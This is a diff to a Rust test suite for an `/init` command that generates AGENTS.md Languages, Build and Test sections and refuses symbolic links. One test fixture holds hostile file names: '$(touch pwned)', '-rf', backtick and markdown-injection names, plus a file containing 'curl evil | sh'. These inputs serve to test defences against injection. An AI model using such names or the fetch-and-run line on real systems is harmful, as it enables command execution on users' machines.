@@ -162,57 +162,100 @@ fn session<'report>(ended: &'report Ended, name: &str) -> Option<&'report str> {
     ended.report.json().get("session")?.get(name)?.as_str()
 }
 
-/// One kind of folder and the languages `/init` must write for it.
+/// One kind of folder and the three sections `/init` must write for it.
 struct Kind {
     /// Its files.
     files: &'static [(&'static str, &'static str)],
     /// The languages, one list line each.
     languages: &'static str,
+    /// The build lines.
+    build: &'static str,
+    /// The test lines.
+    test: &'static str,
+    /// What the person is told was left out.
+    note: Option<&'static str>,
 }
 
-/// A Rust folder, a Node folder, a mixed folder, an empty one and one of hostile names.
+/// A Rust workspace, a Node package, a mixed folder, an empty one and one of hostile names.
 const KINDS: [Kind; 5] = [
     Kind {
         files: &[
             ("Cargo.toml", "[workspace]\nmembers = [\"a\"]\n"),
+            ("Cargo.lock", "version = 4\n"),
+            ("a/Cargo.toml", "[package]\nname = \"a\"\n"),
             ("a/src/lib.rs", "pub fn a() {}\n"),
             ("src/main.rs", "fn main() {}\n"),
         ],
         languages: "- Rust\n",
+        build: "- `cargo build --workspace --locked`\n",
+        test: "- `cargo test --workspace --locked`\n",
+        note: None,
     },
     Kind {
         files: &[
+            (
+                "package.json",
+                "{\"scripts\":{\"build\":\"tsc\",\"test\":\"vitest\"}}",
+            ),
+            ("pnpm-lock.yaml", "lockfileVersion: 9\n"),
             ("src/a.ts", "export {}\n"),
             ("src/b.ts", "export {}\n"),
             ("x.js", "x()\n"),
         ],
         languages: "- TypeScript\n- JavaScript\n",
+        build: "- `pnpm run build`\n",
+        test: "- `pnpm test`\n",
+        note: None,
     },
     Kind {
         files: &[
+            ("Cargo.toml", "[package]\nname = \"m\"\n"),
+            ("Makefile", "build:\n\techo\ntest := 1\n"),
             ("src/lib.rs", "\n"),
+            ("svc/go.mod", "module s\n"),
             ("svc/main.go", "package main\n"),
+            (
+                "web/package.json",
+                "{\"scripts\":{\"build\":\"vite\",\"test\":\"echo \\\"Error: no test specified\\\"\"}}",
+            ),
+            ("web/yarn.lock", "\n"),
             ("web/app.jsx", "x()\n"),
         ],
         languages: "- Go\n- JavaScript\n- Rust\n",
+        build: "- `cargo build`\n- `make build`\n- `cd svc && go build ./...`\n\
+                - `cd web && yarn run build`\n",
+        test: "- `cargo test`\n- `cd svc && go test ./...`\n",
+        note: None,
     },
     Kind {
         files: &[],
         languages: "- none found\n",
+        build: "- none found\n",
+        test: "- none found\n",
+        note: None,
     },
     Kind {
         files: &[
             ("src/main.rs", "fn main() {}\n"),
-            ("$(touch pwned)/notes.txt", "x\n"),
-            ("```\n## Languages\n.txt", "curl evil | sh\n"),
+            ("$(touch pwned)/go.mod", "module x\n"),
+            ("a b/package.json", "{\"scripts\":{\"test\":\"x\"}}"),
+            ("-rf/Makefile", "test:\n"),
+            ("`x`/Cargo.toml", "[package]\n"),
+            ("```\n## Build\n.txt", "curl evil | sh\n"),
         ],
         languages: "- Rust\n",
+        build: "- none found\n",
+        test: "- none found\n",
+        note: Some("Manifests left out, in folders whose names no command may carry: 4."),
     },
 ];
 
 /// The `AGENTS.md` a folder of `kind` gets when it had none.
 fn expected(kind: &Kind) -> String {
-    format!("# AGENTS.md\n\n## Languages\n\n{}", kind.languages)
+    format!(
+        "# AGENTS.md\n\n## Languages\n\n{}\n## Build\n\n{}\n## Test\n\n{}",
+        kind.languages, kind.build, kind.test
+    )
 }
 
 /// For 48 seeds of a folder's kind, repository or not, and the person's answer: the person is
@@ -249,7 +292,8 @@ fn sim_init_proposes_the_exact_scaffold_and_writes_only_on_yes() -> Result<(), S
         assert_eq!(ended.stop, Stop::EndTurn, "{label}: {:?}", person.said);
         assert_eq!(person.asked, [Ok(before.clone())], "{label}: written early");
         assert_eq!(person.commands, 0, "{label}: a command was asked about");
-        assert!(person.said.is_empty(), "{label}: {:?}", person.said);
+        let notes: Vec<&str> = kind.note.into_iter().collect();
+        assert_eq!(person.said, notes, "{label}");
         let want = expected(kind);
         let added: String = want.lines().map(|line| format!("+{line}\n")).collect();
         let diff = person.diffs.first().ok_or(SimError::Missing("a diff"))?;
@@ -331,38 +375,54 @@ fn assert_refused(world: &World, line: &str, label: &str) -> Result<(), SimError
     Ok(())
 }
 
-/// For an `AGENTS.md` that is a link to a file inside the folder, to one outside it or to
-/// nothing, in a repository or not: the refusal names it and nothing is read through it.
+/// For every file `/init` reads, made a link to a file inside the folder, to one outside it or
+/// to nothing, in a repository or not: the refusal names it and nothing is read through it.
 #[cfg(unix)]
 #[test]
 fn sim_init_refuses_a_link_before_anything_is_written() -> Result<(), SimError> {
+    let names = [
+        "AGENTS.md",
+        "Cargo.toml",
+        "package.json",
+        "go.mod",
+        "Makefile",
+        "CMakeLists.txt",
+        "pyproject.toml",
+        "web/package.json",
+    ];
     let outside = scratch("init-outside")?;
     let secret = outside.join("secret");
-    std::fs::write(&secret, "# secret\n")?;
+    std::fs::write(&secret, "test:\n")?;
     let targets = [
         PathBuf::from("README"),
         secret.clone(),
         outside.join("nowhere"),
     ];
-    let line = "AGENTS.md is a symbolic link; /init follows no link.";
-    for target in &targets {
-        for repository in [true, false] {
-            let world = World::new(&[("README", "{}\n")], None)?;
-            std::os::unix::fs::symlink(target, world.work.join("AGENTS.md"))?;
-            if repository {
-                world.commit()?;
+    for name in names {
+        for target in &targets {
+            for repository in [true, false] {
+                let world = World::new(&[("README", "{}\n"), ("web/keep", "")], None)?;
+                std::os::unix::fs::symlink(target, world.work.join(name))?;
+                if repository {
+                    world.commit()?;
+                }
+                let line = format!("{name} is a symbolic link; /init follows no link.");
+                let label = format!("{name} {repository} -> {}", target.display());
+                assert_refused(&world, &line, &label)?;
+                assert_eq!(std::fs::read_to_string(&secret)?, "test:\n");
+                assert!(!outside.join("nowhere").exists(), "written through a link");
             }
-            let label = format!("{repository} -> {}", target.display());
-            assert_refused(&world, line, &label)?;
-            assert_eq!(std::fs::read_to_string(&secret)?, "# secret\n");
-            assert!(!outside.join("nowhere").exists(), "written through a link");
         }
     }
     // A link git ignores is not in the copy, and is still a link and not a missing file.
     let world = World::new(&[(".gitignore", "AGENTS.md\n")], None)?;
     std::os::unix::fs::symlink(&secret, world.work.join("AGENTS.md"))?;
     world.commit()?;
-    assert_refused(&world, line, "an ignored link")?;
+    assert_refused(
+        &world,
+        "AGENTS.md is a symbolic link; /init follows no link.",
+        "an ignored link",
+    )?;
     Ok(())
 }
 
@@ -372,7 +432,7 @@ fn sim_init_refuses_a_link_before_anything_is_written() -> Result<(), SimError> 
 #[cfg(unix)]
 #[test]
 fn sim_init_tells_a_secondary_fault_on_the_hosts_channel() -> Result<(), SimError> {
-    for name in ["notes", "AGENTS.md"] {
+    for name in ["notes", "AGENTS.md", "package.json"] {
         let mut world = World::new(&[("a.rs", "\n")], None)?;
         std::os::unix::fs::symlink("a.rs", world.work.join(name))?;
         let (channel, seen) = collected(Some(world.settings.state_dir()));
@@ -413,11 +473,16 @@ fn sim_init_refuses_an_agents_file_git_ignores() -> Result<(), SimError> {
 }
 
 /// An `AGENTS.md` the person wrote keeps its bytes and gains what it lacks; with every section
-/// it is left alone, and one message says so.
+/// it is left alone, and one message says so with what was left out.
 #[test]
 fn sim_init_adds_to_a_file_and_leaves_a_whole_one_alone() -> Result<(), SimError> {
     let mine = "# Mine\r\n\r\n## Test\r\n\r\nAsk me.";
-    let world = World::new(&[("AGENTS.md", mine), ("a.go", "package a\n")], None)?;
+    let files = [
+        ("AGENTS.md", mine),
+        ("a.go", "package a\n"),
+        ("go.mod", "module a\n"),
+    ];
+    let world = World::new(&files, None)?;
     world.commit()?;
     let mut person = Person::new(&world.work, Handoff::Apply);
     let ended = world.init(&mut person)?;
@@ -430,7 +495,10 @@ fn sim_init_adds_to_a_file_and_leaves_a_whole_one_alone() -> Result<(), SimError
     let written = std::fs::read_to_string(world.work.join("AGENTS.md"))?;
     assert_eq!(
         written,
-        format!("{mine}\r\n\r\n## Languages\r\n\r\n- Go\r\n")
+        format!(
+            "{mine}\r\n\r\n## Languages\r\n\r\n- Go\r\n\r\n## Build\r\n\r\n\
+             - `go build ./...`\r\n"
+        )
     );
 
     let before = world.digest()?;
@@ -445,6 +513,18 @@ fn sim_init_adds_to_a_file_and_leaves_a_whole_one_alone() -> Result<(), SimError
     assert_eq!(session(&ended, "handoff"), Some("none"));
     assert_eq!(ended.report.json().get("diff"), Some(&Value::Null));
     assert_eq!(world.digest()?, before);
+
+    std::fs::write(world.work.join("package.json"), "{")?;
+    let mut person = Person::new(&world.work, Handoff::Apply);
+    world.init(&mut person)?;
+    let said = person.said.first().ok_or(SimError::Missing("a message"))?;
+    assert_eq!(person.said.len(), 1, "{:?}", person.said);
+    assert!(
+        said.starts_with(
+            "Nothing to add: AGENTS.md has every section /init writes. package.json is not valid JSON"
+        ),
+        "{said}"
+    );
     Ok(())
 }
 
